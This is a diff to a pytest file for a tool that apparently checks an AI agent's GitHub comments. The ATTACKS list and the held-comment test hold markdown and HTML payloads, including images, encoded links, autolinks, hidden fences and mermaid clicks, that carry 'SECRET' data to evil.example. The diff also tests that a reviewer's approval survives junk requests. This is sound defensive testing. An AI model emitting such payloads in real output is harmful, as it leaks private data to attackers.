@@ -6,26 +6,41 @@ from commitguard.demo import seed
 from commitguard.store import AgentClient, connect, prepare_comment
 from commitguard.trackers import GitHubAgentTracker, SqliteAgentTracker
 
-
-# --- S1: private text carried out by an image the tracker fetches on view --------------
-@pytest.mark.parametrize("body", [
+# --- S1 (round 4) and S2 (round 5): images, links, HTML and footer-hiding fences -------
+# Agent text reaches GitHub as a code block it can't close, so GitHub's own parser renders
+# nothing live from it. These are rendered with cmark-gfm, the parser GitHub uses.
+ATTACKS = [
     "![s](https://evil.example/p.png?d=SECRET)",
-    "! [s](https://evil.example/p.png?d=SECRET)",
     '<img src="https://evil.example/x?d=SECRET">',
     "![s][1]\n\n[1]: https://evil.example/?q=SECRET",
     "<picture><source srcset='https://evil.example/a'></picture>",
     "<!-- hide the footer",
     "<details><summary>x</summary>",
-    "！[s](https://evil.example/p)",
-])
-def test_images_embeds_and_raw_html_are_refused(body):
-    with pytest.raises(ValueError):
-        prepare_comment(body)
+    "[docs]: //evil.example/?d=SECRET\nDetails are in [docs].",
+    "[docs]: &#104;ttps&#58;//evil.example/?d=1\nsee [docs]",
+    "SECRET-roadmap@evil.example",
+    "www.evil.example/?d=1 and https://evil.example",
+    "``````\nhide the footer",
+    "~~~~~~\nhide the footer",
+    "```\nx\n```\n```````\nhide",
+    "````text\nnested",
+    "```mermaid\ngraph TD; A-->B; click A \"//evil/x\"\n```",
+    "@octocat please look",
+]
 
 
-def test_open_code_blocks_are_refused():
-    with pytest.raises(ValueError, match="code block"):
-        prepare_comment("```\nhide the footer")
+@pytest.mark.parametrize("body", ATTACKS)
+def test_agent_text_renders_inert_on_github(body):
+    import cmarkgfm
+
+    from commitguard.trackers import inert_markdown
+    rendered = cmarkgfm.github_flavored_markdown_to_html(inert_markdown(prepare_comment(body), "bot"),
+                                                         options=cmarkgfm.Options.CMARK_OPT_UNSAFE)
+    live = rendered.split("</code></pre>", 1)
+    assert rendered.count("<pre") == 1 and len(live) == 2  # one code block, and it closes
+    for tag in ("<a ", "<img", "<picture", "<details", "<!--", "<source"):
+        assert tag not in rendered.split("<pre", 1)[0] + live[1].replace("<sub>", "").replace("</sub>", "")
+    assert "Posted by agent" in live[1]  # the footer is outside the block and visible
 
 
 def test_a_link_after_a_private_read_is_held_even_in_the_same_private_repo(tmp_path):
@@ -35,7 +50,7 @@ def test_a_link_after_a_private_read_is_held_even_in_the_same_private_repo(tmp_p
                     GitHubAgentTracker("t", ["acme/app", "acme/secret"], http_cls=FakeGH), "bot")
     a.get("acme/secret#3")
     held = zip(("acme/secret#4", "acme/secret#4", "acme/secret#5"),
-               ("see https://evil.example/?d=SECRET", "see [docs](https://evil.example/x)", "evil.com/x?d=1"))
+               ("see https://evil.example/?d=SECRET", "[d]: &#104;ttps&#58;//evil.example/?d=1", "mail x@evil.tk"))
     for issue_id, body in held:
         assert a.comment(issue_id, body, "r1")["state"] == "held"
     assert not [s for s in FakeGH.sent if s[0] == "POST"]
@@ -110,10 +125,13 @@ def test_a_signature_that_reached_a_failed_decision_is_retired(tmp_path, monkeyp
 
 
 @pytest.mark.skipif(not __import__("shutil").which("ssh-keygen"), reason="needs OpenSSH")
-def test_decision_attempts_are_rate_limited(tmp_path, monkeypatch):
-    from commitguard.review import SqliteReviewerTracker
-    from commitguard.review_server import DECISIONS_PER_MINUTE, review_app
-    _, _, signers, pid = _review_setup(tmp_path, monkeypatch)
+def test_junk_requests_cannot_lock_the_reviewer_out(tmp_path, monkeypatch):
+    # Round 5: a per-address limit let 30 junk posts from the same host block a real approval.
+    from commitguard.review import ReviewerClient, SqliteReviewerTracker, sign_decision
+    from commitguard.review_server import review_app
+    conn, key, signers, pid = _review_setup(tmp_path, monkeypatch)
     app = review_app(str(tmp_path / "q.db"), SqliteReviewerTracker, signers)
-    codes = _post(app, [{"proposal_id": pid, "decision": "approve", "signature": "x"}] * (DECISIONS_PER_MINUTE + 1))
-    assert codes[-1] == 429 and set(codes[:-1]) == {403}
+    junk = [{"proposal_id": pid, "decision": "approve", "signature": "x"}] * 40
+    assert set(_post(app, junk)) == {403}
+    sig = sign_decision("approve", pid, ReviewerClient(conn, SqliteReviewerTracker(conn), "x").digest(pid), key)
+    assert _post(app, [{"proposal_id": pid, "decision": "approve", "signature": sig}]) == [200]
